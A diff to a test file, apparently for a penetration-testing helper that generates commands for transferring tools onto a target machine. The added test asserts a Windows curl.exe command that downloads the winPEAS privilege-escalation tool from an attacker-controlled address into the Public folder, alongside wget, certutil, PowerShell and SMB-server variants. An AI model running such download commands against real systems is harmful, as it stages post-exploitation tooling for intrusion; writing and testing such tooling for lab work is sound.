@@ -92,9 +92,30 @@ test("the transfer command uses port 80 and the file name", () => {
   assert.ok("lines" in bundle);
   if ("lines" in bundle) {
     assert.match(bundle.lines[0].command, /\/custom\/mine\.txt/);
-    assert.match(bundle.lines[4].command, /^cd \/tmp\/transfer && impacket-smbserver/);
-    assert.match(bundle.lines[4].command, /\\desk\\mine\.txt/);
+    assert.match(bundle.lines[5].command, /^cd \/tmp\/transfer && impacket-smbserver/);
+    assert.match(bundle.lines[5].command, /\\desk\\mine\.txt/);
   }
+});
+
+test("curl.exe is a Windows transfer client that saves into Public", () => {
+  const plan = transferPlan({ host: "10.10.14.5", port: "80", file: "winPEASx64.exe", os: "windows", client: "curl-win" });
+  assert.ok(!("error" in plan));
+  if (!("error" in plan)) {
+    assert.equal(plan.command, "curl.exe -o C:\\Users\\Public\\winPEASx64.exe http://10.10.14.5:80/winPEASx64.exe");
+    assert.match(plan.why, /curl\.exe -o/);
+  }
+  const nested = transferPlan({ host: "10.10.14.5", port: "8080", file: "custom/mine.exe", os: "windows", client: "curl-win" });
+  assert.ok(!("error" in nested));
+  if (!("error" in nested)) assert.equal(nested.command, "curl.exe -o C:\\Users\\Public\\mine.exe http://10.10.14.5:8080/custom/mine.exe");
+  assert.ok("error" in transferPlan({ host: "10.10.14.5", port: "80", file: "winPEASx64.exe", os: "linux", client: "curl-win" }));
+  const bundle = transferBundle({ host: "10.10.14.5", port: "80", file: "winPEASx64.exe" });
+  assert.ok("lines" in bundle);
+  if ("lines" in bundle) {
+    assert.deepEqual(bundle.lines.map((line) => line.label), ["curl", "wget", "certutil", "iwr", "curl.exe", "smb"]);
+    assert.equal(bundle.lines[4].command, "curl.exe -o C:\\Users\\Public\\winPEASx64.exe http://10.10.14.5:80/winPEASx64.exe");
+  }
+  const panel = readFileSync(new URL("../components/uploads-panel.tsx", import.meta.url), "utf8");
+  assert.match(panel, /<option value="iwr">PowerShell IWR<\/option>\s*<option value="curl-win">curl\.exe<\/option>/);
 });
 
 test("the custom folder config is gitignored", () => {
